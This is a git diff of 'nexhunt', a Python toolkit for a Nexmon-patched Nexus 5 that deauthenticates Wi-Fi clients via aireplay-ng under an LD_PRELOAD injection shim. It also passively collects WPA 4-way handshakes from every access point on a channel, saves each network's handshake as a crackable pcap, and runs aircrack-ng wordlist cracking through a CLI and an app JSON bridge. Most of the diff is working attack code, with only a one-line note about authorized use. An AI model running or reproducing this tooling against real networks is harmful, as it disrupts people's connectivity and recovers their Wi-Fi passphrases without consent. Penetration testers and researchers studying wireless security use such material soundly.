@@ -1,20 +1,22 @@
 #!/usr/bin/env python3
 """nexhunt - Nexmon-native Wi-Fi toolkit for Nexus 5 (BCM4339).
 
-Bypasses aircrack's osdep layer (which fails SIOCSIWMODE on this driver) by
-using raw AF_PACKET sockets for capture/injection and nexutil for radio
-control. Run inside the Kali chroot as root, on the NetHunter terminal.
+Capture uses tcpdump + nexutil for monitor-mode radio control. Injection (deauth)
+goes through the Nexmon shim (aireplay-ng under LD_PRELOAD=libfakeioctl.so) — the
+raw AF_PACKET approach counts frames but does not radiate on this driver, so the
+shim (the same one the Hijacker app uses) is what actually works. Run inside the
+Kali chroot as root, on the NetHunter terminal.
 
-Pure functions (chanspec, build_deauth, parse_*, eapol_complete) are unit-
-tested off-device. Everything that touches the radio is verified on-device.
+Pure functions (chanspec, parse_*, eapol_complete, _deauth_cmd) are unit-tested
+off-device. Everything that touches the radio is verified on-device.
 """
 
 import atexit
+import argparse
+import hashlib
 import json
 import os
 import shutil
-import socket
-import struct
 import subprocess
 import sys
 import tempfile
@@ -27,9 +29,9 @@ import time
 NEXUTIL = "/system/xbin/nexutil"
 SETPROP = "/system/bin/setprop"
 GETPROP = "/system/bin/getprop"
+IP = "ip"                           # /system/bin/ip; operates on the shared netns
 SUPPLICANT_SVC = "p2p_supplicant"   # Android 6 combined station+p2p supplicant
 BROADCAST = "ff:ff:ff:ff:ff:ff"
-RADIOTAP = struct.pack("<BBHI", 0, 0, 8, 0)  # version, pad, len=8, present=0
 DEFAULT_IFACE = "wlan0"
 HANDSHAKE_DIR = "/root/handshakes"
 LOG_DIR = "/root/nexhunt"
@@ -44,7 +46,16 @@ LOG_FILE = "/root/nexhunt/nexhunt.log"
 # bind-mount of the nethunter folder makes it writable (see docs/where-logs-are.md).
 PUBLIC_LOG_DIR = "/sdcard/nethunter"
 PUBLIC_LOG_FILE = "/sdcard/nethunter/nexhunt-log.txt"
+# Nexmon frame-injection toolchain, staged here at deploy time (see
+# tools/stage-inject.sh). Raw AF_PACKET injection does NOT radiate on the Nexmon
+# bcmdhd driver; the working method — the one the Hijacker app uses — is
+# aireplay-ng run under the libfakeioctl shim, which routes injection through the
+# Nexmon firmware. deauth() shells out to these.
+INJECT_DIR = "/root/nexinj"
+INJECT_AIREPLAY = "/root/nexinj/aireplay-ng"
+INJECT_SHIM = "/root/nexinj/libfakeioctl.so"
 PUBLIC_LOG_HEADER = "# nexhunt activity log - one line per action, newest at the bottom.\n"
+REPORT_DIR = "/sdcard/nexhunt/reports"
 REQUIRED_TOOLS = ["tcpdump", "editcap", "tshark", "aircrack-ng"]
 # Per-tool "does it actually execute?" probe args (rc==127 means it does not).
 TOOL_PROBE = {
@@ -70,27 +81,6 @@ def channel_supported(channel):
         return 1 <= int(channel) <= 14
     except (TypeError, ValueError):
         return False
-
-
-# --------------------------------------------------------------------------
-# inject: frame builders (pure)
-# --------------------------------------------------------------------------
-
-def mac_to_bytes(mac):
-    """'94:6a:77:49:d5:65' -> 6 raw bytes."""
-    return bytes.fromhex(mac.replace(":", ""))
-
-
-def build_deauth(bssid, client=BROADCAST, reason=7):
-    """Radiotap + 802.11 deauth. addr1=receiver(client), addr2/3=AP(bssid)."""
-    fc = b"\xc0\x00"      # type=mgmt, subtype=deauth(12)
-    dur = b"\x00\x00"
-    seq = b"\x00\x00"
-    return (RADIOTAP + fc + dur
-            + mac_to_bytes(client)
-            + mac_to_bytes(bssid)
-            + mac_to_bytes(bssid)
-            + seq + struct.pack("<H", reason))
 
 
 # --------------------------------------------------------------------------
@@ -199,6 +189,14 @@ def parse_eapol_msgnrs(lines):
 def eapol_complete(msgnrs):
     """Crackable WPA handshake needs M2 (SNonce+MIC) plus an ANonce (M1 or M3)."""
     return 2 in msgnrs and (1 in msgnrs or 3 in msgnrs)
+
+
+def complete_bssids(eapol_lines):
+    """From EAPOL field-lines (bssid \\t msgnr), return the sorted list of BSSIDs
+    that have a crackable 4-way. Used by passive capture to find every network on
+    a parked channel that has completed a handshake. Pure."""
+    per = parse_eapol_msgnrs(eapol_lines)
+    return sorted(b for b, nums in per.items() if eapol_complete(nums))
 
 
 # --------------------------------------------------------------------------
@@ -408,18 +406,72 @@ def monitor_state():
     return "2" if "monitor: 2" in out else "0"
 
 
+# Whether we've already dropped the Wi-Fi association this monitor session.
+# Reset by restore_wifi() (which reassociates), so each new session re-does it.
+_DISASSOCIATED = {"done": False}
+
+
+def _disassociate():
+    """Drop any Wi-Fi association so the firmware releases its channel lock.
+
+    While the phone is associated (especially on a 5GHz AP), the Nexmon firmware
+    pins the monitor channel to the association's channel and silently ignores
+    channel-set — so 2.4GHz hopping fails. Stopping the supplicant and bouncing
+    the interface frees it. Best-effort (all `run`, never raises); restore_wifi()
+    reassociates on exit. The user never has to touch Wi-Fi settings for this."""
+    # Stopping the supplicant tears down the association (which is what pins the
+    # channel) without disrupting the radio. We deliberately do NOT `ip link
+    # down` the interface: on some marginal units that leaves monitor mode
+    # unrecoverable ("read != 2"). Just make sure the interface is up.
+    run([SETPROP, "ctl.stop", SUPPLICANT_SVC])
+    run([SETPROP, "ctl.stop", "wpa_supplicant"])
+    time.sleep(2)
+    run([IP, "link", "set", DEFAULT_IFACE, "up"])
+    time.sleep(2)
+
+
+def _enable_monitor(tries=6, settle=1.0):
+    """Enable monitor mode, retrying briefly. Straight after the interface bounce
+    in _disassociate() the firmware can take a couple of seconds before `-m2`
+    reads back as active, so a single strict check (monitor_on) is too eager."""
+    for _ in range(tries):
+        _nex("-m2")
+        time.sleep(settle)
+        if monitor_state() == "2":
+            return
+    raise NexhuntError([NEXUTIL, "-m2"], 1,
+                       "monitor mode not active after enable (read != 2)")
+
+
 def ensure_monitor(channel):
-    """Set the channel FIRST, then only re-assert monitor if it actually
-    dropped. On builds where monitor persists across a chanspec write this
+    """Prepare the radio for a capture on `channel`.
+
+    First time in a session: disassociate (release the firmware channel lock)
+    and enable monitor (with settle-retries after the interface bounce). After
+    that, set the channel FIRST and only re-assert monitor if it actually
+    dropped — on builds where monitor persists across a chanspec write this
     never touches monitor (channel preserved); when it did drop we re-enable
-    and re-apply the channel last (the monitor toggle can reset it)."""
+    and re-apply the channel last (the toggle can reset it)."""
+    if not _DISASSOCIATED["done"]:
+        # Retry the whole disassociate+enable a few times: on marginal radios the
+        # interface bounce sometimes leaves monitor unavailable, and it takes
+        # another full bounce (not just another -m2) to come up.
+        for attempt in range(4):
+            _disassociate()      # frees the 2.4GHz channel lock (leaves mon off)
+            try:
+                _enable_monitor()   # re-enable monitor after the interface bounce
+                break
+            except NexhuntError:
+                if attempt == 3:
+                    raise
+        _DISASSOCIATED["done"] = True
     set_channel(channel)
     if monitor_state() != "2":
         monitor_on()
         set_channel(channel)
 
 
-def restore_wifi(verbose=True, quick_wait=24):
+def restore_wifi(verbose=True, quick_wait=24, record=True):
     """Return the firmware to managed mode and nudge Android to reassociate.
 
     `svc`/`cmd` abort inside the chroot (they need the Android runtime), so we
@@ -436,6 +488,7 @@ def restore_wifi(verbose=True, quick_wait=24):
     or restoration_incomplete."""
     states = []
     failure_reason = ""
+    _DISASSOCIATED["done"] = False   # we're reassociating; next session re-does it
 
     rc = monitor_off()
     if rc == 0:
@@ -443,7 +496,7 @@ def restore_wifi(verbose=True, quick_wait=24):
     elif not failure_reason:
         failure_reason = "monitor_off failed (rc=%d)" % rc
 
-    rc, _o = run(["ip", "link", "set", DEFAULT_IFACE, "up"])
+    rc, _o = run([IP, "link", "set", DEFAULT_IFACE, "up"])
     if rc == 0:
         states.append("interface_up")
     elif not failure_reason:
@@ -478,30 +531,67 @@ def restore_wifi(verbose=True, quick_wait=24):
                   "(~1-2 min from the chroot).")
             print("    To force it instantly, toggle Wi-Fi in Quick Settings.")
 
-    log_event("restore", "ok" if connected else "incomplete", failure_reason,
-              interface=DEFAULT_IFACE)
+    if record:
+        log_event("restore", "ok" if connected else "incomplete", failure_reason,
+                  interface=DEFAULT_IFACE)
     return {"ok": connected, "states": states,
             "failure_reason": failure_reason}
 
 
 # --------------------------------------------------------------------------
-# inject: raw-socket injection (device I/O)
+# inject: Nexmon-shim injection via aireplay-ng (device I/O)
 # --------------------------------------------------------------------------
 
-def deauth(bssid, client=BROADCAST, count=64, iface="wlan0"):
-    """Send `count` deauth frames via raw AF_PACKET (bypasses osdep).
-    Returns frames sent. Caller must have monitor on + channel set."""
-    frame = build_deauth(bssid, client)
-    s = socket.socket(socket.AF_PACKET, socket.SOCK_RAW, 0)
+def _inject_env():
+    """Environment for running the staged Android aireplay under the Nexmon
+    shim: LD_PRELOAD the ioctl-faking lib, point the loader at the bionic libs,
+    and set ANDROID_ROOT/DATA (bionic wants them). Pure/testable."""
+    env = dict(os.environ)
+    env["LD_LIBRARY_PATH"] = "%s:/system/lib" % INJECT_DIR
+    env["LD_PRELOAD"] = INJECT_SHIM
+    env["ANDROID_ROOT"] = "/system"
+    env["ANDROID_DATA"] = "/data"
+    env["PATH"] = "%s:%s" % (INJECT_DIR, env.get("PATH", "/usr/sbin:/usr/bin:/bin"))
+    return env
+
+
+def _deauth_cmd(bssid, client=BROADCAST, bursts=4, iface=DEFAULT_IFACE):
+    """Build the aireplay-ng deauth argv. Pure/testable."""
+    cmd = [INJECT_AIREPLAY, "--deauth", str(bursts), "-a", bssid]
+    if client and client != BROADCAST:
+        cmd += ["-c", client]
+    cmd += ["--ignore-negative-one", iface]
+    return cmd
+
+
+def deauth(bssid, client=BROADCAST, count=64, iface=DEFAULT_IFACE):
+    """Deauthenticate via aireplay-ng run under the Nexmon injection shim.
+
+    Raw AF_PACKET injection does NOT radiate on the Nexmon bcmdhd driver (frames
+    are counted by the kernel but never reach the air — verified on two phones),
+    so nexhunt drives the same path the Hijacker app uses: aireplay-ng with
+    LD_PRELOAD=libfakeioctl.so, which routes injection through the Nexmon
+    firmware. The toolchain is staged at INJECT_DIR by the deploy step. Caller
+    must have monitor mode on the AP's channel already (use ensure_monitor).
+
+    `count` is the historical frame count; aireplay sends in bursts, so we map it
+    to max(1, count//16) bursts. Returns the burst count sent (best-effort)."""
+    if not os.path.exists(INJECT_AIREPLAY):
+        raise NexhuntError([INJECT_AIREPLAY], 127,
+                           "nexmon inject toolchain not staged at %s — run "
+                           "tools/stage-inject.sh (see docs/deauth-injection.md)"
+                           % INJECT_DIR)
+    bursts = max(1, count // 16)
+    cmd = _deauth_cmd(bssid, client, bursts, iface)
     try:
-        s.bind((iface, 0))
-        sent = 0
-        for _ in range(count):
-            s.send(frame)
-            sent += 1
-        return sent
-    finally:
-        s.close()
+        subprocess.run(cmd, env=_inject_env(), stdout=subprocess.DEVNULL,
+                       stderr=subprocess.DEVNULL, timeout=max(20, bursts * 4))
+    except subprocess.TimeoutExpired:
+        pass          # aireplay ran its full duration; the bursts still went out
+    except FileNotFoundError:
+        raise NexhuntError(cmd, 127, "aireplay-ng not executable at %s"
+                           % INJECT_AIREPLAY)
+    return bursts
 
 
 # --------------------------------------------------------------------------
@@ -560,13 +650,17 @@ def _peek_encap(raw):
 
 def convert(raw, out):
     """Re-tag an EN10MB monitor capture to a decodable 802.11 pcap. editcap is
-    a must-succeed step, so it goes through run_checked (raises on failure)."""
+    a must-succeed step, so it goes through run_checked (raises on failure).
+
+    `-F pcap` forces classic pcap output: editcap defaults to pcapng, which
+    tshark reads fine (so handshake detection works) but aircrack-ng rejects
+    ('not a pcap or IVs file') — so the crack would silently read 0 packets."""
     tag = _ENCAP["tag"] or _peek_encap(raw)
     if tag is None:
         tag = _DEFAULT_ENCAP          # empty capture: harmless default, no cache
     else:
         _ENCAP["tag"] = tag           # cache the confirmed detection
-    run_checked(["editcap", "-T", tag, raw, out])
+    run_checked(["editcap", "-F", "pcap", "-T", tag, raw, out])
     return out
 
 
@@ -611,18 +705,26 @@ def grab(channel, dwell, scratch):
     return convert(raw, rt)
 
 
-def scan(channels=range(1, 12), dwell=3):
-    """Hop channels, return (aps_dict, clients_dict). Requires monitor on."""
+def scan(channels=range(1, 12), dwell=3, event_sink=None):
+    """Hop channels, return (aps_dict, clients_dict). Requires monitor on.
+
+    `event_sink`, when provided, receives JSON-compatible progress mappings.
+    The terminal path leaves it unset; JSON mode uses it for the Android UI.
+    """
     all_ap_lines, all_client_lines = [], []
     scratch = tempfile.mkdtemp(prefix="nexhunt_")
     try:
-        for ch in channels:
+        channels = list(channels)
+        for index, ch in enumerate(channels, 1):
             if not channel_supported(ch):
                 # 5GHz (or garbage) channel: skip cleanly instead of letting
                 # chanspec() raise ValueError and abort the whole sweep.
                 log_event("scan", "skipped",
                           "unsupported channel (2.4GHz only)", channel=ch)
                 continue
+            if event_sink:
+                event_sink({"event": "channel_started", "channel": ch,
+                            "index": index, "total": len(channels)})
             try:
                 rt = grab(ch, dwell, scratch)
             except NexhuntError as e:
@@ -636,9 +738,16 @@ def scan(channels=range(1, 12), dwell=3):
                                     TSHARK_AP_FIELDS)
             all_client_lines += _tshark(rt, "wlan.fc.type==2",
                                         TSHARK_CLIENT_FIELDS)
+            if event_sink:
+                event_sink({"event": "channel_complete", "channel": ch,
+                            "index": index, "total": len(channels)})
     finally:
         shutil.rmtree(scratch, ignore_errors=True)
-    return parse_aps(all_ap_lines), parse_clients(all_client_lines)
+    aps, clients = parse_aps(all_ap_lines), parse_clients(all_client_lines)
+    if event_sink:
+        event_sink({"event": "scan_complete", "aps": len(aps),
+                    "clients": sum(len(v) for v in clients.values())})
+    return aps, clients
 
 
 # --------------------------------------------------------------------------
@@ -706,11 +815,85 @@ def capture_handshake(ap, client=BROADCAST, timeout_s=60, deauth_burst=30):
         shutil.rmtree(scratch, ignore_errors=True)
 
 
+def _extract_handshake(converted, bssid, out):
+    """Write just `bssid`'s frames (its 4-way + beacons) from an already-converted
+    capture into `out` as classic pcap, so each saved handshake is a clean,
+    single-network, aircrack-readable file."""
+    run_checked(["tshark", "-r", converted, "-Y", "wlan.addr==%s" % bssid,
+                 "-F", "pcap", "-w", out])
+    return out
+
+
+def passive_capture(channel, poll=4, on_event=None):
+    """Park on `channel` in monitor mode and capture WPA handshakes from every AP
+    on it, transmitting nothing. Each network's 4-way is saved to HANDSHAKE_DIR
+    the moment it completes. Runs until KeyboardInterrupt (Ctrl-C). Returns
+    {bssid: saved_path}. The radio never leaves `channel` (no hopping)."""
+    os.makedirs(HANDSHAKE_DIR, exist_ok=True)
+    ensure_monitor(channel)                 # disassociate + monitor + park
+    scratch = tempfile.mkdtemp(prefix="nexhunt_pass_")
+    raw = os.path.join(scratch, "cap.pcap")
+    snap = os.path.join(scratch, "snap.pcap")
+    proc = None
+    saved = {}                              # bssid -> saved path
+    ssids = {}                              # bssid -> ssid (learned from beacons)
+    start = time.time()
+    try:
+        try:
+            proc = subprocess.Popen(
+                ["tcpdump", "-i", DEFAULT_IFACE, "-U", "-Z", "root", "-w", raw],
+                stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)
+        except FileNotFoundError:
+            log_event("passive", "error", "tcpdump not found", channel=channel)
+            return saved
+        print("[*] parked on channel %d - passive capture, Ctrl-C to stop" % channel)
+        while True:
+            time.sleep(poll)
+            if not _pcap_ready(raw):
+                continue
+            try:
+                convert(raw, snap)          # tolerate torn tail; retry next poll
+            except NexhuntError:
+                continue
+            for b, info in parse_aps(_tshark(
+                    snap, "wlan.fc.type_subtype==0x0008", TSHARK_AP_FIELDS)).items():
+                ssids.setdefault(b, info.get("ssid") or b)
+            fresh = [b for b in complete_bssids(_tshark(
+                snap, "eapol",
+                ["-e", "wlan.bssid", "-e", "wlan_rsna_eapol.keydes.msgnr"]))
+                if b not in saved]
+            for b in fresh:
+                ssid = ssids.get(b, b)
+                out = os.path.join(HANDSHAKE_DIR, "%s_%s_%d.pcap" % (
+                    _safe_name(ssid), b.replace(":", ""), int(time.time())))
+                try:
+                    _extract_handshake(snap, b, out)
+                except NexhuntError:
+                    out = os.path.join(HANDSHAKE_DIR, "%s_%s_%d.pcap" % (
+                        _safe_name(ssid), b.replace(":", ""), int(time.time())))
+                    convert(raw, out)       # fallback: full snapshot, still crackable
+                saved[b] = out
+                print("\n[+] handshake: %s (%s) -> %s" % (ssid, b, out))
+                log_event("passive", "saved", channel=channel, path=out)
+                if on_event:
+                    on_event({"event": "handshake", "bssid": b, "ssid": ssid,
+                              "path": out})
+            print("\r    ch%d | %ds | %d handshakes | %d APs seen   "
+                  % (channel, int(time.time() - start), len(saved), len(ssids)),
+                  end="", flush=True)
+    except KeyboardInterrupt:
+        print("\n[*] stopping passive capture (%d handshakes)" % len(saved))
+    finally:
+        _stop_proc(proc)
+        shutil.rmtree(scratch, ignore_errors=True)
+    return saved
+
+
 # --------------------------------------------------------------------------
 # crack: aircrack-ng (device I/O)
 # --------------------------------------------------------------------------
 
-def crack(pcap, wordlist):
+def crack(pcap, wordlist, output_sink=None):
     """Run aircrack-ng against pcap+wordlist. Returns the key if found, else
     None. Streams aircrack output to the terminal."""
     if not os.path.exists(pcap):
@@ -724,7 +907,10 @@ def crack(pcap, wordlist):
     key = None
     for raw in proc.stdout:
         line = raw.decode("utf-8", "replace")
-        print(line, end="")
+        if output_sink:
+            output_sink({"event": "crack_output", "text": line})
+        else:
+            print(line, end="")
         if "KEY FOUND" in line:
             start = line.find("[")
             end = line.find("]")
@@ -868,6 +1054,24 @@ class Session:
         log_event("scan", "ok")
         print("[+] %d APs, %d with clients" % (len(self.aps), len(self.clients)))
 
+    def do_passive(self):
+        """Park on a channel and passively grab handshakes from every AP on it."""
+        busy = sorted(set(a["channel"] for a in self.aps.values()
+                          if channel_supported(a["channel"])))
+        if busy:
+            print("channels with APs from the last scan: %s"
+                  % ", ".join(str(c) for c in busy))
+        sel = input("channel to park on (1-14)> ").strip()
+        try:
+            channel = int(sel)
+        except ValueError:
+            print("[!] enter a channel number 1-14")
+            return
+        if not channel_supported(channel):
+            print("[!] channel must be 1-14 (2.4GHz)")
+            return
+        passive_capture(channel)
+
     def _ap_list(self):
         return sorted(self.aps.values(), key=lambda a: a["signal"], reverse=True)
 
@@ -971,9 +1175,10 @@ def main():
     atexit.register(on_exit)
     s = Session()
     _menu("main", [
-        ("Scan for networks", s.do_scan),
-        ("Targets", s.do_targets),
-        ("Crack a handshake", s.do_crack),
+        ("Scan networks           - see who's out there + their channels", s.do_scan),
+        ("Passive capture   [best] - park on a channel, grab handshakes", s.do_passive),
+        ("Active capture           - deauth a target to force a handshake", s.do_targets),
+        ("Crack a capture", s.do_crack),
     ])
 
 
@@ -1002,17 +1207,287 @@ def selftest():
     print("log:", _log_location_hint())
 
 
+def _json_emit(payload):
+    """Write one newline-delimited JSON event for the Android bridge."""
+    print(json.dumps(payload, sort_keys=True, default=str), flush=True)
+
+
+def _json_check(name, ok, detail=""):
+    event = {"event": "check", "name": name,
+             "status": "ok" if ok else "error"}
+    if detail:
+        event["detail"] = detail
+    _json_emit(event)
+    return ok
+
+
+def _json_preflight():
+    """Non-destructive checks suitable for the Android home screen."""
+    _json_emit({"event": "preflight_started"})
+    checks = []
+    checks.append(_json_check("root", os.geteuid() == 0,
+                             "run through su as root"))
+    iface_ok = os.path.exists("/sys/class/net/" + DEFAULT_IFACE)
+    checks.append(_json_check("interface", iface_ok, DEFAULT_IFACE))
+    nex_ok = os.path.exists(NEXUTIL)
+    checks.append(_json_check("nexutil", nex_ok, NEXUTIL))
+    checks.append(_json_check("python", bool(sys.executable)))
+    for tool in REQUIRED_TOOLS:
+        present = shutil.which(tool) is not None
+        checks.append(_json_check(tool, present, "install in the Kali chroot"))
+    capture_ok = _dir_writable(HANDSHAKE_DIR)
+    reports_ok = _dir_writable(REPORT_DIR)
+    checks.append(_json_check("capture_storage", capture_ok, HANDSHAKE_DIR))
+    checks.append(_json_check("report_storage", reports_ok, REPORT_DIR))
+    info = _device_info()
+    _json_emit({"event": "device_info", "model": info.get("model"),
+                "firmware": info.get("firmware"), "interface": DEFAULT_IFACE,
+                "supported_chipset": "BCM4339 / Nexus 5"})
+    _json_emit({"event": "preflight_complete", "ok": all(checks)})
+    return 0 if all(checks) else 1
+
+
+def _json_selftest():
+    """Run the monitor round-trip with structured output and cleanup."""
+    if _json_preflight() != 0:
+        return 1
+    try:
+        monitor_on()
+        _json_emit({"event": "monitor_check", "status": monitor_state()})
+        return 0
+    except (NexhuntError, OSError) as error:
+        _json_emit({"event": "error", "code": "monitor_check_failed",
+                    "message": str(error)})
+        return 1
+    finally:
+        _json_cleanup()
+
+
+def _json_scan(channels, dwell):
+    channels = [int(ch) for ch in channels]
+    _json_emit({"event": "scan_started", "channels": channels,
+                "dwell_seconds": dwell})
+    aps, clients = scan(channels=channels, dwell=dwell, event_sink=_json_emit)
+    ap_rows = sorted(aps.values(), key=lambda row: row["signal"], reverse=True)
+    client_rows = {bssid: sorted(values) for bssid, values in clients.items()}
+    snapshot = {
+        "schema": 1,
+        "generated_at": time.time(),
+        "device": _device_info(),
+        "channels": channels,
+        "dwell_seconds": dwell,
+        "aps": ap_rows,
+        "clients": client_rows,
+    }
+    os.makedirs(REPORT_DIR, exist_ok=True)
+    snapshot_path = os.path.join(REPORT_DIR, "latest-scan.json")
+    with open(snapshot_path, "w") as handle:
+        json.dump(snapshot, handle, indent=2, sort_keys=True)
+        handle.write("\n")
+    _json_emit({"event": "scan_result", "aps": ap_rows, "clients": client_rows,
+                "snapshot": snapshot_path})
+    return 0
+
+
+def _capture_metadata(path):
+    stat = os.stat(path)
+    digest = hashlib.sha256()
+    with open(path, "rb") as handle:
+        for block in iter(lambda: handle.read(1024 * 1024), b""):
+            digest.update(block)
+    msgnrs = set()
+    try:
+        lines = _tshark(path, "eapol",
+                        ["-e", "wlan.bssid", "-e",
+                         "wlan_rsna_eapol.keydes.msgnr"])
+        for values in parse_eapol_msgnrs(lines).values():
+            msgnrs.update(values)
+    except (NexhuntError, OSError):
+        pass
+    return {
+        "name": os.path.basename(path),
+        "path": path,
+        "size": stat.st_size,
+        "modified": stat.st_mtime,
+        "sha256": digest.hexdigest(),
+        "messages": sorted(msgnrs),
+        "complete": eapol_complete(msgnrs),
+    }
+
+
+def _json_captures():
+    os.makedirs(HANDSHAKE_DIR, exist_ok=True)
+    rows = []
+    for name in sorted(os.listdir(HANDSHAKE_DIR)):
+        path = os.path.join(HANDSHAKE_DIR, name)
+        if name.endswith(".pcap") and os.path.isfile(path):
+            rows.append(_capture_metadata(path))
+    _json_emit({"event": "captures", "captures": rows})
+    return 0
+
+
+def _report_markdown(snapshot):
+    lines = ["# Nexhunt Wi-Fi Assessment", "",
+             "Generated: %s" % time.strftime("%Y-%m-%d %H:%M:%S",
+                                               time.localtime(snapshot["generated_at"])),
+             "", "## Device", "",
+             "- Model: %s" % snapshot["device"].get("model", "unknown"),
+             "- Firmware: %s" % snapshot["device"].get("firmware", "unknown"),
+             "", "## Access points", "",
+             "| SSID | BSSID | Channel | Signal | Encryption |",
+             "|---|---|---:|---:|---|"]
+    for ap in snapshot.get("aps", []):
+        lines.append("| %s | %s | %s | %s | %s |" %
+                     (ap.get("ssid", ""), ap.get("bssid", ""),
+                      ap.get("channel", ""), ap.get("signal", ""),
+                      ap.get("enc", "")))
+    lines += ["", "## Observed clients", ""]
+    for bssid, clients in snapshot.get("clients", {}).items():
+        lines.append("- `%s`: %s" % (bssid, ", ".join(clients) or "none"))
+    lines += ["", "## Evidence status", "",
+              "This report contains observations from the selected scan "
+              "window. It does not prove ownership, authorization, or device "
+              "presence outside that window."]
+    return "\n".join(lines) + "\n"
+
+
+def _json_report(fmt):
+    source = os.path.join(REPORT_DIR, "latest-scan.json")
+    if not os.path.exists(source):
+        _json_emit({"event": "error", "code": "no_scan",
+                    "message": "run a scan before exporting a report"})
+        return 1
+    with open(source) as handle:
+        snapshot = json.load(handle)
+    os.makedirs(REPORT_DIR, exist_ok=True)
+    extension = "json" if fmt == "json" else "md"
+    path = os.path.join(REPORT_DIR, "nexhunt-report.%s" % extension)
+    if fmt == "json":
+        content = json.dumps(snapshot, indent=2, sort_keys=True) + "\n"
+    else:
+        content = _report_markdown(snapshot)
+    with open(path, "w") as handle:
+        handle.write(content)
+    _json_emit({"event": "report_complete", "format": fmt, "path": path,
+                "bytes": len(content.encode("utf-8"))})
+    return 0
+
+
+def _json_cleanup():
+    """Restore radio state without contaminating the JSON event stream."""
+    try:
+        result = restore_wifi(verbose=False, record=False)
+        _json_emit({"event": "restore_complete", **result,
+                    "connected": result["ok"]})
+    except Exception as error:
+        _json_emit({"event": "error", "code": "restore_failed",
+                    "message": str(error)})
+
+
+def _json_parser():
+    parser = argparse.ArgumentParser(prog="nexhunt --json")
+    sub = parser.add_subparsers(dest="command", required=True)
+    sub.add_parser("preflight")
+    sub.add_parser("selftest")
+    scan_parser = sub.add_parser("scan")
+    scan_parser.add_argument("--dwell", type=int, default=3)
+    scan_parser.add_argument("--channels", nargs="+", type=int,
+                             default=list(range(1, 12)))
+    sub.add_parser("targets")
+    client_parser = sub.add_parser("clients")
+    client_parser.add_argument("--bssid")
+    capture_parser = sub.add_parser("capture")
+    capture_parser.add_argument("--bssid", required=True)
+    capture_parser.add_argument("--ssid", default="hidden")
+    capture_parser.add_argument("--channel", required=True, type=int)
+    capture_parser.add_argument("--client", default=BROADCAST)
+    capture_parser.add_argument("--timeout", type=int, default=60)
+    capture_parser.add_argument("--burst", type=int, default=30)
+    deauth_parser = sub.add_parser("deauth")
+    deauth_parser.add_argument("--bssid", required=True)
+    deauth_parser.add_argument("--channel", required=True, type=int)
+    deauth_parser.add_argument("--client", default=BROADCAST)
+    deauth_parser.add_argument("--count", type=int, default=128)
+    sub.add_parser("captures")
+    crack_parser = sub.add_parser("crack")
+    crack_parser.add_argument("--pcap", required=True)
+    crack_parser.add_argument("--wordlist", required=True)
+    report_parser = sub.add_parser("report")
+    report_parser.add_argument("--format", choices=("json", "markdown"),
+                               default="json")
+    sub.add_parser("restore")
+    return parser
+
+
+def json_mode(argv):
+    """Dispatch the stable, line-oriented bridge used by the APK."""
+    args = _json_parser().parse_args(argv)
+    if args.command in ("scan", "capture", "deauth"):
+        atexit.register(_json_cleanup)
+    try:
+        if args.command == "preflight":
+            return _json_preflight()
+        if args.command == "selftest":
+            return _json_selftest()
+        if args.command in ("scan", "targets", "clients"):
+            return _json_scan(list(range(1, 12)), 3)
+        if args.command == "capture":
+            ap = {"bssid": args.bssid, "ssid": args.ssid,
+                  "channel": args.channel}
+            _json_emit({"event": "capture_started", "bssid": args.bssid,
+                        "channel": args.channel})
+            path = capture_handshake(ap, args.client, args.timeout, args.burst)
+            _json_emit({"event": "capture_complete", "path": path,
+                        "complete": bool(path)})
+            return 0 if path else 2
+        if args.command == "deauth":
+            ensure_monitor(args.channel)
+            sent = deauth(args.bssid, args.client, args.count)
+            _json_emit({"event": "deauth_complete", "bssid": args.bssid,
+                        "client": args.client, "sent": sent})
+            return 0
+        if args.command == "captures":
+            return _json_captures()
+        if args.command == "crack":
+            _json_emit({"event": "crack_started", "pcap": args.pcap})
+            key = crack(args.pcap, args.wordlist, output_sink=_json_emit)
+            _json_emit({"event": "crack_complete", "found": bool(key),
+                        "key": key})
+            return 0 if key else 2
+        if args.command == "report":
+            return _json_report(args.format)
+        if args.command == "restore":
+            result = restore_wifi(verbose=False)
+            _json_emit({"event": "restore_complete", **result,
+                        "connected": result["ok"]})
+            return 0 if result["ok"] else 2
+    except (NexhuntError, OSError, ValueError) as error:
+        _json_emit({"event": "error", "code": "operation_failed",
+                    "message": str(error)})
+        return 1
+    return 1
+
+
 VERSION = "1.0.0"
 
 USAGE = """nexhunt %s - Nexmon-native Wi-Fi toolkit (BCM4339 / Nexus 5)
 
 Usage:
-  python3 nexhunt [--selftest] [--help] [--version]
+  python3 nexhunt                       interactive menu
+  python3 nexhunt passive <channel>     park on a 2.4GHz channel, grab handshakes
+                                        from every AP on it (no transmit; Ctrl-C
+                                        to stop). The recommended mode.
+  python3 nexhunt scan                  list networks + their channels
+  python3 nexhunt active <ch> <bssid> [client]
+                                        deauth a target to force its handshake
+  python3 nexhunt crack <pcap> [wordlist]
+                                        recover a passphrase from a capture
+  python3 nexhunt --selftest            quick on-device checks, then restore
+  python3 nexhunt --json COMMAND        JSON bridge for the Nexhunt Android app
+  python3 nexhunt --version | --help
 
-  (no args)    launch the interactive menu (scan / handshake / deauth / crack)
-  --selftest   quick on-device checks (preflight + monitor mode), then restore
-  --version    print version and exit
-  --help       print this help and exit
+Multi-phone rig: run 'nexhunt passive N' on each phone with a different channel
+(e.g. 1, 6, 11) to cover the band in parallel.
 
 Run as root, inside the Kali NetHunter chroot.
 For networks you OWN or are authorized to test. See SECURITY.md.
@@ -1020,14 +1495,100 @@ Docs: https://github.com/USER/nexhunt
 """ % VERSION
 
 
+def _cli_channel(args):
+    """Parse a channel from CLI args, or prompt. Returns int or None (invalid)."""
+    raw = args[0] if args else input("channel to park on (1-14)> ").strip()
+    try:
+        ch = int(raw)
+    except ValueError:
+        print("[!] channel must be a number 1-14"); return None
+    if not channel_supported(ch):
+        print("[!] channel must be 1-14 (2.4GHz)"); return None
+    return ch
+
+
+def cli_passive(args):
+    """`nexhunt passive <channel>` — park and passively capture until Ctrl-C."""
+    _apply_phone_timezone()
+    ch = _cli_channel(args)
+    if ch is None:
+        return 2
+    atexit.register(on_exit)                # restore Wi-Fi when we exit
+    passive_capture(ch)
+    return 0
+
+
+def cli_scan(args):
+    """`nexhunt scan` — scan 2.4GHz and print a table of networks."""
+    _apply_phone_timezone()
+    atexit.register(on_exit)
+    aps, clients = scan()
+    rows = sorted(aps.values(), key=lambda a: a["signal"], reverse=True)
+    print("\n  SSID                  CH  PWR  ENC   CLIENTS  BSSID")
+    for a in rows:
+        n = len(clients.get(a["bssid"], set()))
+        print("  %-20s %3d %4d  %-5s %5d    %s"
